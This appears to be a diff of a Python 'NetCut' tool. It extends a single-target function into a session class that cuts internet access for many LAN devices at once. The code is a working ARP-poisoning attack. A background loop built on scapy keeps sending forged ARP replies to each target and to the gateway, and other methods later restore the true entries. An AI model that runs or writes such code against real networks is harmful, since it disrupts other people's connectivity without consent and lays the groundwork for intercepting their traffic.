@@ -98,58 +98,114 @@ def mac_of(ip):
     return m.group(1).replace("-", ":").upper() if m else None
 
 
-def start_cut(target_ip, log=print):
+class NetCutSession:
     """
-    Start cutting target_ip's internet. Returns a stop() callable
-    that restores the true ARP entries. Raises with a plain reason
-    when something needed is missing.
+    Cut MANY devices at once. One session, one poison loop:
+
+        s = NetCutSession()
+        s.add("192.168.1.72")      # cut this device
+        s.add("192.168.1.73")      # and this one too
+        s.remove("192.168.1.72")   # give that one back
+        s.restore_all()            # give everyone back
     """
-    try:
+
+    def __init__(self, log=print):
+        self.log = log
+        self._targets = {}          # ip -> mac
+        self._lock = threading.Lock()
+        self._running = False
+        self._ctx = None            # (gateway_ip, gateway_mac, iface, my_mac)
+
+    @property
+    def targets(self):
+        with self._lock:
+            return sorted(self._targets)
+
+    def _context(self, any_ip):
+        if self._ctx:
+            return self._ctx
+        gateway_ip = default_gateway()
+        if not gateway_ip:
+            raise RuntimeError("could not find the default gateway "
+                               "(are you connected to the network?)")
+        iface, _src_ip, my_mac = my_ip_and_mac_for(any_ip)
+        gateway_mac = mac_of(gateway_ip)
+        if not gateway_mac:
+            raise RuntimeError("could not resolve the gateway MAC "
+                               "address on the LAN")
+        self._ctx = (gateway_ip, gateway_mac, iface, my_mac)
+        return self._ctx
+
+    def add(self, target_ip):
+        from scapy.all import ARP, Ether, sendp  # noqa: F401
+        gateway_ip, _gm, _if, _mm = self._context(target_ip)
+        target_mac = mac_of(target_ip)
+        if not target_mac:
+            raise RuntimeError(f"could not resolve {target_ip}'s MAC "
+                               "address (is it awake on the LAN?)")
+        with self._lock:
+            self._targets[target_ip] = target_mac
+            first = not self._running
+            self._running = True
+        self.log(f"[*] NetCut ON for {target_ip} ({target_mac}) via "
+                 f"gateway {gateway_ip} — no monitor hardware involved")
+        if first:
+            threading.Thread(target=self._loop, daemon=True).start()
+
+    def _loop(self):
         from scapy.all import ARP, Ether, sendp
+        while True:
+            with self._lock:
+                items = list(self._targets.items())
+                if not items:
+                    self._running = False
+                    return
+            gateway_ip, gateway_mac, iface, my_mac = self._ctx
+            frames = []
+            for tip, tmac in items:
+                frames.append(Ether(dst=tmac, src=my_mac) / ARP(
+                    op=2, psrc=gateway_ip, hwsrc=my_mac,
+                    pdst=tip, hwdst=tmac))
+                frames.append(Ether(dst=gateway_mac, src=my_mac) / ARP(
+                    op=2, psrc=tip, hwsrc=my_mac,
+                    pdst=gateway_ip, hwdst=gateway_mac))
+            sendp(frames, iface=iface, verbose=False)
+            time.sleep(2)
+
+    def _restore(self, target_ip, target_mac):
+        from scapy.all import ARP, Ether, sendp
+        gateway_ip, gateway_mac, iface, _mm = self._ctx
+        frames = [
+            Ether(dst=target_mac, src=gateway_mac) / ARP(
+                op=2, psrc=gateway_ip, hwsrc=gateway_mac,
+                pdst=target_ip, hwdst=target_mac),
+            Ether(dst=gateway_mac, src=target_mac) / ARP(
+                op=2, psrc=target_ip, hwsrc=target_mac,
+                pdst=gateway_ip, hwdst=gateway_mac),
+        ]
+        for _ in range(3):
+            sendp(frames, iface=iface, verbose=False)
+            time.sleep(0.3)
+
+    def remove(self, target_ip):
+        with self._lock:
+            target_mac = self._targets.pop(target_ip, None)
+        if target_mac and self._ctx:
+            self._restore(target_ip, target_mac)
+        self.log(f"[*] NetCut OFF for {target_ip} — restored")
+
+    def restore_all(self):
+        for ip in self.targets:
+            self.remove(ip)
+
+
+def start_cut(target_ip, log=print):
+    """Single-target convenience wrapper around NetCutSession."""
+    try:
+        import scapy  # noqa: F401
     except ImportError as e:
         raise RuntimeError("scapy is not installed — run: "
                            "pip install -r requirements.txt") from e
-
-    gateway_ip = default_gateway()
-    if not gateway_ip:
-        raise RuntimeError("could not find the default gateway "
-                           "(are you connected to the network?)")
-    iface, _src_ip, my_mac = my_ip_and_mac_for(target_ip)
-    target_mac = mac_of(target_ip)
-    gateway_mac = mac_of(gateway_ip)
-    if not target_mac or not gateway_mac:
-        raise RuntimeError("could not resolve target/gateway MAC "
-                           "addresses on the LAN")
-
-    log(f"[*] NetCut on {target_ip} ({target_mac}) via gateway "
-        f"{gateway_ip} — no monitor hardware involved")
-    stop_flag = {"stop": False}
-
-    def poison():
-        to_target = Ether(dst=target_mac, src=my_mac) / ARP(
-            op=2, psrc=gateway_ip, hwsrc=my_mac,
-            pdst=target_ip, hwdst=target_mac)
-        to_gateway = Ether(dst=gateway_mac, src=my_mac) / ARP(
-            op=2, psrc=target_ip, hwsrc=my_mac,
-            pdst=gateway_ip, hwdst=gateway_mac)
-        while not stop_flag["stop"]:
-            sendp([to_target, to_gateway], iface=iface, verbose=False)
-            time.sleep(2)
-
-    t = threading.Thread(target=poison, daemon=True)
-    t.start()
-
-    def stop():
-        stop_flag["stop"] = True
-        restore_t = Ether(dst=target_mac, src=gateway_mac) / ARP(
-            op=2, psrc=gateway_ip, hwsrc=gateway_mac,
-            pdst=target_ip, hwdst=target_mac)
-        restore_g = Ether(dst=gateway_mac, src=target_mac) / ARP(
-            op=2, psrc=target_ip, hwsrc=target_mac,
-            pdst=gateway_ip, hwdst=gateway_mac)
-        for _ in range(3):
-            sendp([restore_t, restore_g], iface=iface, verbose=False)
-            time.sleep(0.3)
-        log(f"[*] NetCut stopped — {target_ip} restored")
-
-    return stop
+    session = NetCutSession(log=log)
+    session.add(target_ip)
+    return session.restore_all
